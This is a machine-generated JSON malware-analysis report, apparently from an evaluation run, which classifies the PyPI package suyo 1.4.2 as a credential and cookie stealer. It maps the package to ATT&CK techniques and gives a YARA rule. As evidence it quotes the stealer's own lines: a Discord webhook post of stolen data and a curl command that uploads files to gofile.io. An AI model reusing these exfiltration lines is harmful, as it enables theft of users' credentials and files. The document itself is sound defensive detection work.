@@ -1,0 +1,214 @@
+{
+  "package": {
+    "name": "suyo",
+    "version": "1.4.2",
+    "sha256": "85978a848c543e1df6ef39839add2c798a6d023ee6389944057d0da9aef2ffb4",
+    "files_count": 8
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "suyo_stealer",
+    "behavior_type": "stealer",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2025-09-19-suyo-v1.4",
+      "giống mẫu 2025-09-19-suyo-v1.3.0"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Trong core.py: thu thập thông tin máy (hostname, hệ điều hành, IP, thư mục), biến môi trường, token và file chứa tài khoản, mật khẩu, cookie của trình duyệt và ảnh chụp màn hình rồi gửi ra ngoài qua webhook Discord (discord.com)",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "suyo/core.py",
+        "line": 36,
+        "snippet": "h00k = \"https://discord.com/api/webhooks/DA_CHE_WEBHOOK_DISCORD_5\""
+      },
+      "evidence_ids": [
+        "E33",
+        "E29",
+        "E31",
+        "E32",
+        "E30"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Gửi dữ liệu đánh cắp qua webhook Discord.",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "suyo/core.py",
+        "line": 123,
+        "snippet": "requests.post(h00k, data={'payload_json': dumps(payload)}, files=files)"
+      },
+      "evidence_ids": [
+        "E18",
+        "E24"
+      ]
+    },
+    {
+      "description": "Tải và chạy mã từ URL.",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "suyo/core.py",
+        "line": 634,
+        "snippet": "r = subprocess.Popen(f\"curl -F \\\"file=@{path}\\\" https://{gofileserver}.gofile.io/uploadFile\", shell=True, stdout=subprocess.PIPE, stderr=subprocess.PI…"
+      },
+      "evidence_ids": [
+        "E20"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "webhook",
+      "value": "https://discord.com/api/webhooks/DA_CHE_WEBHOOK_DISCORD_5",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "suyo/core.py",
+        "line": 36
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI suyo==1.4.2 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại suyo/core.py:82",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1041",
+      "name": "Exfiltration Over C2 Channel",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại suyo/core.py:82",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "semgrep_scan: rule cmp198-shell-download-exec tại suyo/core.py:634",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1567",
+      "name": "Exfiltration Over Web Service",
+      "evidence": "semgrep_scan: rule cmp198-webhook-url tại suyo/core.py:36",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1555.003",
+      "name": "Credentials from Password Stores: Credentials from Web Browsers",
+      "evidence": "semgrep_scan: rule cmp198-credential-paths tại suyo/core.py:429",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "evidence": "static_facts: rule T1059.004 tại suyo/core.py:634",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1113",
+      "name": "Screen Capture",
+      "evidence": "static_facts: rule T1113 tại suyo/core.py:17",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1552.001",
+      "name": "Unsecured Credentials: Credentials In Files",
+      "evidence": "static_facts: rule T1552.001 tại suyo/core.py:647",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_suyo_stealer\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"85978a848c543e1df6ef39839add2c798a6d023ee6389944057d0da9aef2ffb4\"\n        package = \"suyo==1.4.2\"\n        behavior = \"stealer\"\n    strings:\n        $ioc0 = \"https://discord.com/api/webhooks/DA_CHE_WEBHOOK_DISCORD_5\" ascii wide nocase\n        $ioc0_b64 = \"https://discord.com/api/webhooks/DA_CHE_WEBHOOK_DISCORD_5\" base64\n    condition:\n        filesize < 2MB and (any of ($ioc*))\n}\n",
+  "yara_test": {
+    "tpr": 1.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 4,
+    "tool_calls": 4,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 12573,
+    "seconds": 25.03,
+    "ram_peak_mb": 433.1,
+    "ram_agent_peak_mb": 98.5,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 9,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 1,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "verify_targets": 3,
+    "verify": "before_final",
+    "verdict_before_check": "malicious",
+    "check": {
+      "data": "Gửi dữ liệu đánh cắp qua webhook Discord.",
+      "destination": "https://discord.com/api/webhooks/DA_CHE_WEBHOOK_DISCORD_5",
+      "fits_purpose": "False"
+    },
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 41,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 1,
+      "levels": [
+        0
+      ],
+      "level": 0,
+      "tune": {
+        "tpr": 1.0,
+        "fpr": 0.0
+      },
+      "tpr": 1.0,
+      "fpr": 0.0,
+      "tpr_other": 1.0,
+      "other_total": 2,
+      "family_filter": "suyo_stealer",
+      "meets_target": true,
+      "ioc_only": {
+        "tpr": 1.0,
+        "fpr": 0.0,
+        "tpr_other": 1.0
+      },
+      "ms": 413
+    },
+    "package_subdir": "tmp/tmpubycn2vs/suyo"
+  },
+  "log_file": "eval/results/20261231_chinhthuc-200x3/logs/20261230_234113_890418_2025-09-19-suyo-v1.4.2.jsonl"
+}
